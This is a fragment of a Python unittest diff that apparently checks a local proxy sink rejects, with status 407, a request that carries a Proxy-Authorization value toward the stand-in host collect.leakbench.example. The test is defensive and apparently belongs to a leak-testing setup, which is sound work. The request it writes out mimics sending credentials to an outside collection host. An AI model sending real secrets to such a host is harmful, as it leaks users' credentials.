+                conn = http.client.HTTPConnection("127.0.0.1", sink.port, timeout=5)
+                conn.request("GET", "http://collect.leakbench.example/", headers={"Proxy-Authorization": value})
+                self.assertEqual(conn.getresponse().status, 407)
+                conn.close()
+        self.assertEqual(lengths, [(32, 32)] * 3)
 
 
 class TheActivityLog(unittest.TestCase):
